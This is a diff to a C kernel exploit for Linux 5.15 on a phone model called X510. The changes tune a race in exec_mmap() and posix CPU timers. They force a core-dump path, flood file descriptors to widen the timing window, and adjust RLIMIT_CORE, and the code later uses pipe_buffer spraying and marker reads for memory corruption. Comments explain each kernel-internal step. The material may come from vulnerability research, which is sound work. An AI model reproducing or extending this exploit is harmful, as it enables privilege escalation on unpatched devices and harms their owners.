@@ -1100,20 +1100,68 @@ static int killer_fn(void *x)
 {
     int tid, tgid;
     (void)x;
-    pin(2);
+    pin(0);
     while (!(tid = atomic_load(&g_exec_tid)))
         sched_yield();
+    if (tid <= 1)
+        _exit(0);
     tgid = atomic_load(&g_target_tgid);
     for (;;)
     {
+        if (atomic_load(&g_exec_tid) != tid)
+            _exit(0);
         long r = syscall(SYS_tgkill, tgid, tid, 0);
         if (r < 0 && errno == ESRCH)
             break;
         sched_yield();
     }
-    syscall(SYS_tgkill, tgid, tgid, SIGKILL);
     atomic_store(&g_stop, 1);
-    _exit(0);
+    /*
+     * X510 is 5.15: exec_mmap() takes mmap_read_lock(), not
+     * mmap_read_lock_killable().  A pending SIGKILL alone cannot fail the
+     * exec there.  Instead enter a core-dump attempt in this process (which
+     * shares the old mm): coredump_wait() sets old_mm->core_state and zaps
+     * the other mm users with SIGKILL, and exec_mmap() returns -EINTR on
+     * its core_state check after taking the mmap read lock.  The task then
+     * exits before posix_cpu_timers_exit(), leaving the stale timer node.
+     * RLIMIT_CORE=1 aborts the dump right after coredump_wait().
+     */
+    *(volatile unsigned long *)0 = 0xdeadUL;
+    _exit(1);
+}
+
+#define EXTRA_FDS 16384
+static int g_extra_fds[EXTRA_FDS];
+
+static void open_many_fds(void)
+{
+    struct rlimit rl;
+    int n = 0;
+
+    /*
+     * Keep the exec thread's unshare_files() busy after de_thread() so the
+     * coredump helper queues on old_mm->mmap_lock first.  The helpers above
+     * share this files table (CLONE_FILES), and the killer stays alive in
+     * coredump_wait(), so the table is still shared after the old leader is
+     * released and unshare_files() has to duplicate it.  Distinct opens make
+     * dup_fd() touch many file objects; close a few at the end so the runtime
+     * always keeps free descriptors even when open() stopped at EMFILE.
+     */
+    if (!getrlimit(RLIMIT_NOFILE, &rl) && rl.rlim_cur < rl.rlim_max)
+    {
+        rl.rlim_cur = rl.rlim_max;
+        (void)setrlimit(RLIMIT_NOFILE, &rl);
+    }
+    while (n < EXTRA_FDS)
+    {
+        int fd = open("/dev/null", O_RDONLY);
+
+        if (fd < 0)
+            break;
+        g_extra_fds[n++] = fd;
+    }
+    for (int i = 0; i < 32 && n > 0; i++)
+        close(g_extra_fds[--n]);
 }
 static int spawn_vm_helper(int (*fn)(void *))
 {
@@ -1121,7 +1169,8 @@ static int spawn_vm_helper(int (*fn)(void *))
                     MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
     if (st == MAP_FAILED)
         return -1;
-    int p = clone(fn, (char *)st + HELPER_STACK, CLONE_VM | SIGCHLD, NULL);
+    int p = clone(fn, (char *)st + HELPER_STACK,
+                  CLONE_VM | CLONE_FILES | SIGCHLD, NULL);
     if (p < 0)
         munmap(st, HELPER_STACK);
     return p;
@@ -1187,8 +1236,20 @@ static void run_target(void)
 {
     pthread_t th;
     sigset_t set;
+    struct rlimit crl;
     atomic_store(&g_target_tgid, (int)getpid());
     pin(2);
+    /* Make the core-dump attempt pass the dumpable check. */
+    (void)prctl(PR_SET_DUMPABLE, 1, 0, 0, 0);
+    /* 1 aborts the dump right after coredump_wait(); see killer_fn(). */
+    if (!getrlimit(RLIMIT_CORE, &crl))
+    {
+        if (crl.rlim_max >= 1)
+        {
+            crl.rlim_cur = 1;
+            (void)setrlimit(RLIMIT_CORE, &crl);
+        }
+    }
     if (prepare_fragmented_range())
         _exit(110);
     for (int i = 0; i < LOCKERS; i++)
@@ -1196,6 +1257,7 @@ static void run_target(void)
             _exit(111);
     if (spawn_vm_helper(killer_fn) < 0)
         _exit(112);
+    open_many_fds();
     sigemptyset(&set);
     sigaddset(&set, SIGRTMIN);
     pthread_sigmask(SIG_BLOCK, &set, NULL);
@@ -1234,13 +1296,11 @@ static void park_forever(const char *why)
     logf("[!] %s -- parking without reap (zombie held)\n", why);
     fflush(stdout);
     /*
-     * Stop the vm helpers before sleeping: the lockers spin mprotect loops
-     * pinned to CPUs 1/3 and the killer spins tgkill on CPU 2, and a parked
-     * parent never reaps them.  Left running they starve the softdog kthread
-     * and the phone panics with "Software Watchdog Timer expired 100s"
-     * a few minutes later.  g_stop ends the mprotect loop; exec_tid=1 makes
-     * the killer's tgkill fail with ESRCH (no such tid in the target) so it
-     * takes its exit path instead of spinning forever.
+     * Best-effort stop for any VM helpers running in this process (the
+     * trigger child is forked, so its own helper copies are independent).
+     * Left running, spin loops pinned to CPU 0/1/3 starve the softdog kthread
+     * and the phone panics with "Software Watchdog Timer expired 100s" a few
+     * minutes later.
      */
     atomic_store(&g_exec_tid, 1);
     atomic_store(&g_stop, 1);
@@ -3337,8 +3397,9 @@ int main(int argc, char **argv)
                         continue;
                     errno = 0;
                     rn = read(pf[0], &val, sizeof(val));
-                    logf("[+] marker candidate %d read n=%zd val=%#llx\n",
-                         k, rn, val);
+                    rerr = errno;
+                    logf("[+] marker candidate %d read n=%zd errno=%d "
+                         "val=%#llx\n", k, rn, rerr, val);
                     /* The fake pipe_buffer page is no longer needed. */
                     drain_spray(0);
                     if (rn == 8 && val == 0x1122334455667788ULL)
